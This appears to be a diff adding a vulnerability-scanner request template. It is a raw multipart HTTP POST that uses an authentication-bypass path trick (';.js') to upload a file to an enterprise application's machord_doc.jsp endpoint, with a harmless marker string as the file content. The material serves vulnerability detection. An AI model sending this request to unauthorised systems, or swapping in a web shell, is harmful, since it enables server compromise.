@@ -1,0 +1,33 @@
+POST /entsoft_en/Storage/machord_doc.jsp;.js?formID=upload&machordernum&fileName=tURzL4fNNNyf8g7H7Hb4SWfdmV12321.txt&strAffixStr&oprfilenam=null&gesnum HTTP/1.1
+Host: {{Hostname}}
+Accept: text/html,application/xhtml+xml,application/xml;q=0.9,image/avif,image/webp,image/apng,*/*;q=0.8,application/signed-exchange;v=b3;q=0.9
+Accept-Encoding: gzip
+Accept-Language: zh-CN,zh;q=0.9
+Connection: keep-alive
+Content-Length: 617
+Content-Type: multipart/form-data; boundary=----WebKitFormBoundaryQzxXQpKIb1f32N11
+Cookie: 
+User-Agent: Mozilla/5.0 (Windows NT 6.1; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/108.0.5359.98 Safari/537.36
+
+------WebKitFormBoundaryQzxXQpKIb1f32N11
+Content-Disposition: form-data; name="oprfilenam"
+
+null
+------WebKitFormBoundaryQzxXQpKIb1f32N11
+Content-Disposition: form-data; name="uploadflg"
+
+0
+------WebKitFormBoundaryQzxXQpKIb1f32N11
+Content-Disposition: form-data; name="strAffixStr"
+
+
+------WebKitFormBoundaryQzxXQpKIb1f32N11
+Content-Disposition: form-data; name="selfilenam"
+
+
+------WebKitFormBoundaryQzxXQpKIb1f32N11
+Content-Disposition: form-data; name="uploadfile"; filename="tURzL4fNNNyf8g7H7Hb4SWfdmV12321.txt"
+Content-Type: image/png
+
+fubotttwaz
+------WebKitFormBoundaryQzxXQpKIb1f32N11--
